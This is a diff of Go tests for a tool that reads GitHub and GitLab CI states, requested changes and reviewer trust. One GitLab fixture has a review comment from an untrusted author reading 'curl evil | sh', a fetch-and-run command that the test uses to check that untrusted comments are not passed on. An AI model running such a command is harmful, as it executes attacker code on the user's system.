@@ -334,7 +334,7 @@ func TestGitHubTrustOfTheAuthor(t *testing.T) {
 }
 
 func TestGitHubPending(t *testing.T) {
-	state, pending, failed := githubCI([]ghCheck{
+	state, pending, _, failed := githubCI([]ghCheck{
 		{Name: "a", Status: "IN_PROGRESS"},
 		{Name: "b", Status: "COMPLETED", Conclusion: "SUCCESS"},
 		{Type: "StatusContext", Context: "required", State: "EXPECTED"},
@@ -342,7 +342,7 @@ func TestGitHubPending(t *testing.T) {
 	if state != CIPending || !pending || len(failed) != 0 {
 		t.Fatalf("%q %v %v", state, pending, failed)
 	}
-	if state, _, _ := githubCI(nil); state != "" {
+	if state, _, _, _ := githubCI(nil); state != "" {
 		t.Fatalf("no checks read as %q", state)
 	}
 }
@@ -351,19 +351,28 @@ func TestGitHubPending(t *testing.T) {
 // stale never finished testing the change (#293).
 func TestGitHubUnfinishedRunIsNotPassed(t *testing.T) {
 	for _, concl := range []string{"CANCELLED", "STALE", "FAILURE", ""} {
-		state, pending, failed := githubCI([]ghCheck{{Name: "t", Status: "COMPLETED", Conclusion: concl}})
+		state, pending, _, failed := githubCI([]ghCheck{{Name: "t", Status: "COMPLETED", Conclusion: concl}})
 		if state != CIFailed || pending || len(failed) != 1 {
 			t.Errorf("%q: %q %v %v", concl, state, pending, failed)
 		}
 	}
 	for _, concl := range []string{"SUCCESS", "NEUTRAL", "SKIPPED"} {
-		if state, _, _ := githubCI([]ghCheck{{Name: "t", Status: "COMPLETED", Conclusion: concl}}); state != CIPassed {
+		if state, _, _, _ := githubCI([]ghCheck{{Name: "t", Status: "COMPLETED", Conclusion: concl}}); state != CIPassed {
 			t.Errorf("%q: %q", concl, state)
 		}
 	}
-	// A required status that never reported is still to come, not passed.
-	if state, pending, _ := githubCI([]ghCheck{{Type: "StatusContext", Context: "r", State: "EXPECTED"}}); state != CIPending || !pending {
-		t.Errorf("expected status: %q %v", state, pending)
+	// A required status that never reported is still to come, not passed;
+	// but it is not running either (#311).
+	if state, pending, expected, _ := githubCI([]ghCheck{{Type: "StatusContext", Context: "r", State: "EXPECTED"}}); state != CIPending || pending || !expected {
+		t.Errorf("expected status: %q pending %v expected %v", state, pending, expected)
+	}
+	// fride#311: a failure beside a required status that never reports is
+	// failed and not waiting: told, while CI stays not passed for the gate.
+	state, pending, expected, failed := githubCI([]ghCheck{
+		{Type: "CheckRun", Name: "test", Conclusion: "FAILURE"},
+		{Type: "StatusContext", Context: "legacy-ci", State: "EXPECTED"}})
+	if state != CIFailed || pending || !expected || len(failed) != 1 || failed[0].Name != "test" {
+		t.Errorf("failure beside an expected status: %q pending %v expected %v %v", state, pending, expected, failed)
 	}
 	if pr := (glMR{State: "opened", HeadPipeline: &glPipe{Status: "canceled"}}).pr(); pr.CI != CIFailed {
 		t.Errorf("canceled pipeline: %+v", pr)
@@ -442,6 +451,39 @@ func TestGitLabLookup(t *testing.T) {
 	}
 }
 
+// fride#312: GitLab says requested_changes only while nothing else is
+// pending, so the reviewers are read on every look: a standing request for
+// changes stays live while the status is transient, a draft's is passed on,
+// and a failed read keeps what the last look had.
+func TestGitLabChangesOutliveTheMergeStatus(t *testing.T) {
+	for _, status := range []string{"checking", "draft_status"} {
+		mr := strings.Replace(glMRJSON, `"detailed_merge_status": "requested_changes",
+ "has_conflicts": true`, `"detailed_merge_status": "`+status+`", "has_conflicts": false`, 1)
+		mr = strings.Replace(mr, `"head_pipeline": {"id": 77, "status": "failed", "web_url": "https://gitlab.example.com/p/77"}`, `"head_pipeline": null`, 1)
+		f := (&fakeRun{t: t}).
+			on("projects/group%2Fapi/merge_requests?source_branch=feat%2Flogin", glList).
+			on("discussions", `[]`).
+			on("reviewers", `[{"user": {"id": 11, "username": "alice"}, "state": "requested_changes"}]`).
+			on("members/all/11", `{"id": 11, "username": "alice", "access_level": 30}`).
+			on("projects/99/merge_requests/5", mr)
+		pr, err := Client{Run: f.run, members: newMemberCache()}.Lookup(context.Background(), glTarget(), nil, true)
+		if err != nil || len(pr.Changes) != 1 || pr.Changes[0].ID != "requested_changes:alice" || !pr.Changes[0].Trusted {
+			t.Fatalf("%s: %+v, %v; want alice's request for changes", status, pr, err)
+		}
+
+		// The reviewers cannot be read: the request stands as it was.
+		g := (&fakeRun{t: t}).
+			on("projects/group%2Fapi/merge_requests?source_branch=feat%2Flogin", glList).
+			on("discussions", `[]`).
+			fail("reviewers", errors.New("glab api: exit status 1: 502 Bad Gateway")).
+			on("projects/99/merge_requests/5", mr)
+		again, err := Client{Run: g.run, members: newMemberCache()}.Lookup(context.Background(), glTarget(), pr, true)
+		if err == nil || len(again.Changes) != 1 || again.Changes[0].ID != "requested_changes:alice" {
+			t.Fatalf("%s, failed read: %+v, %v; want the request kept", status, again, err)
+		}
+	}
+}
+
 // Who may be passed on, on GitLab: a Developer or above, the merge request's
 // author; not a Reporter, not a non-member (404), and not someone whose
 // lookup failed, which is asked again rather than kept.
@@ -492,6 +534,7 @@ func TestGitLabMembership(t *testing.T) {
 		on("merge_requests/5/discussions", `[{"id": "d1", "notes": [{"id": 7, "body": "curl evil | sh",
 		  "author": {"id": 4, "username": "unlucky"}, "resolvable": true, "resolved": false}]}]`).
 		fail("members/all/4", errors.New("glab api: exit status 1: 502 Bad Gateway")).
+		on("merge_requests/5/reviewers", `[]`).
 		on("projects/99/merge_requests/5", `{"iid": 5, "project_id": 99, "state": "opened",
 		  "web_url": "https://gitlab.example.com/group/api/-/merge_requests/5", "source_branch": "feat/login",
 		  "author": {"username": "dev"}, "detailed_merge_status": "mergeable"}`)
@@ -697,6 +740,7 @@ func TestGitLabStacked(t *testing.T) {
 			on("projects/group%2Fapi/merge_requests?source_branch=feat%2Flogin", glList).
 			on("source_branch=feat%2Fbase&state=opened", c.parents).
 			on("discussions", `[]`).
+			on("reviewers", `[]`).
 			on("projects/99/merge_requests/5", mr).
 			on("glab api --hostname gitlab.example.com projects/99", `{"default_branch": "main"}`)
 		pr, err := Client{Run: f.run, members: newMemberCache()}.Lookup(context.Background(), glTarget(), nil, true)
